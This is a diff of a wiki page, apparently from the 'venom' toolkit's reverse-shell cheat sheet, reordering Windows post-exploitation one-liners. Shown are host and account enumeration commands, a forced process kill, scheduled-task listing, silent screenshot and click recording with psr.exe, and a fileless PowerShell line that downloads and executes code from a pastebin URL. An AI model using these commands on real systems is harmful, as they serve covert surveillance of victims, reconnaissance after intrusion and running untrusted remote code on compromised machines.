@@ -16,41 +16,37 @@
 
 ### :octocat: Host-Enumeration
 
-⭕ Stop remote process(s) 🔑 **Privileges:** UserLand
-
-    cmd /c Taskkill /F /IM Python.exe
-
 ⭕ Basic target host enumeration 🔑 **Privileges:** UserLand
 
     systeminfo|findstr "Host OS Type"
-
-⭕ List Host Schedule Tasks. 🔑 **Privileges:** UserLand
-
-    cmd /c schtasks|findstr "Ready Running"
-
-⭕ Capture desktop screenshot and save to TMP (FileLess) 🔑 **Privileges:** UserLand
-
-    iex(iwr("https://pastebin.com/raw/L8BVTDV6"))
 
 ⭕ List Host Accounts 🔑 **Privileges:** UserLand
 
     Get-LocalUser|Select-Object Name,Enabled,Description
 
-⭕ List Host Process(s) Running. 🔑 **Privileges:** UserLand
+⭕ Capture desktop screenshot and save to TMP (FileLess) 🔑 **Privileges:** UserLand
 
-    Get-Process|Select-Object Name,Path,Company,Product,StartTime
-
-⭕ List Host Groups Available (SID) 🔑 **Privileges:** UserLand
-
-    Get-LocalUser|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon|ft
-
-⭕ List Host Applications Installed. 🔑 **Privileges:** UserLand
-
-    Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* | Select-Object DisplayName, DisplayVersion | Format-Table -AutoSize
+    iex(iwr("https://pastebin.com/raw/L8BVTDV6"))
 
 ⭕ Capture screenshots and userclicks for 4 seconds (storage: $Env:TMP) 🔑 **Privileges:** UserLand
 
     psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop
+
+⭕ Stop remote process(s) 🔑 **Privileges:** UserLand
+
+    cmd /c Taskkill /F /IM Python.exe
+
+⭕ List Host Schedule Tasks. 🔑 **Privileges:** UserLand
+
+    cmd /c schtasks|findstr "Ready Running"
+
+⭕ List Host Process(s) Running. 🔑 **Privileges:** UserLand
+
+    Get-Process|Select-Object Name,Path,Company,Product,StartTime
+
+⭕ List Host Applications Installed. 🔑 **Privileges:** UserLand
+
+    Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* | Select-Object DisplayName, DisplayVersion | Format-Table -AutoSize
 
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
@@ -141,6 +137,10 @@
 <br /><br />
 
 ### :octocat: Host-Credentials
+
+⭕ List Host Groups Available (SID) 🔑 **Privileges:** UserLand
+
+    Get-LocalUser|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon|ft
 
 |cmdline|Description|
 |---|---|
